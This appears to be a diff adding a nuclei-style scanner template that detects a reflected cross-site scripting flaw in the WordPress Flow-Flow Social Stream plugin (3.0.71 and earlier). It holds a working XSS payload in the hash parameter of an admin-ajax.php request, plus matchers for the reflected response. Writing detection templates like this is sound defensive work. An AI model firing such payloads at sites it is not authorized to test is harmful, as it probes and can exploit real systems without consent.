@@ -1,0 +1,38 @@
+id: flow-flow-social-stream-xss
+name: WordPress Flow-Flow Social Stream <=3.0.71 - Cross-Site Scripting
+author: alph4byt3
+severity: medium
+description: WordPress Flow-Flow Social Stream 3.0.7.1 and prior is vulnerable to cross-site scripting.
+tags:
+- xss
+- wordpress
+- wpscan
+- vuln
+- nuclei
+references:
+- https://wpscan.com/vulnerability/8354b34e-40f4-4b70-bb09-38e2cf572ce9
+info:
+  cwe-id: CWE-79
+  cvss-score: 5.4
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:L/UI:R/S:C/C:L/I:L/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /wp-admin/admin-ajax.php?action=fetch_posts&stream-id=1&hash=%3Cimg%20src=x%20onerror=alert(document.domain)%3E
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - '"hash":"<img src=x onerror=alert(document.domain)>"'
+    - '"errors"'
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
